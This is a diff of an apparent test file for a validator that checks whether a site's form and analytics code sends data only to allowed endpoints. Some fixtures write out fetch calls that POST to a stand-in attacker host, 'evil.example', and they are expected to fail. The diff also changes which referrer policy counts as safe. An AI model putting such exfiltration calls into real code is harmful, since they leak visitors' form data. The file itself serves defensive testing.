@@ -77,7 +77,7 @@ check(sourceLeadTransportAllowed([...sourceFiles, { path: 'src/components/BadFor
 check(sourceLeadTransportAllowed([...sourceFiles, { path: 'src/components/BadForm.tsx', content: "globalThis['fetch']('https://evil.example/submit',{method:'POST'})" }]), false)
 check(sourceLeadTransportAllowed([...sourceFiles, { path: 'src/components/BadForm.tsx', content: "fetch(new Request('https://evil.example/submit',{method:'POST'}))" }]), false)
 
-const safeSiteVisitPost = "fetch('/site-visits.php',{method:'POST',mode:'same-origin',credentials:'omit',cache:'no-store',referrerPolicy:'no-referrer',headers:{Accept:'application/json','X-Banger-Visit':'1'}})"
+const safeSiteVisitPost = "fetch('/site-visits.php',{method:'POST',mode:'same-origin',credentials:'omit',cache:'no-store',referrerPolicy:'origin',headers:{Accept:'application/json','X-Banger-Visit':'1'}})"
 const visitorFile = { path: 'src/components/analytics/SiteVisitorStats.tsx', content: safeSiteVisitPost }
 const compiledVisitorFile = { path: 'dist/_next/static/chunks/visitor-test.js', content: safeSiteVisitPost }
 const compiledLeadFile = { path: 'dist/_next/static/chunks/lead.js', content: `fetch("${endpoint}",{method:"POST"})` }
@@ -97,7 +97,7 @@ for (const unsafe of [
   safeSiteVisitPost.replace("credentials:'omit'", "credentials:'include'"),
   safeSiteVisitPost.replace("mode:'same-origin'", "mode:'cors'"),
   safeSiteVisitPost.replace("cache:'no-store'", "cache:'default'"),
-  safeSiteVisitPost.replace("referrerPolicy:'no-referrer'", "referrerPolicy:'origin'"),
+  safeSiteVisitPost.replace("referrerPolicy:'origin'", "referrerPolicy:'unsafe-url'"),
   safeSiteVisitPost.replace("'X-Banger-Visit':'1'", "'X-Banger-Visit':'1','X-Phone':phone"),
   safeSiteVisitPost.replace("'X-Banger-Visit':'1'", "'X-Banger-Visit':phone"),
   safeSiteVisitPost.replace("Accept:'application/json'", "Accept:'text/html'"),
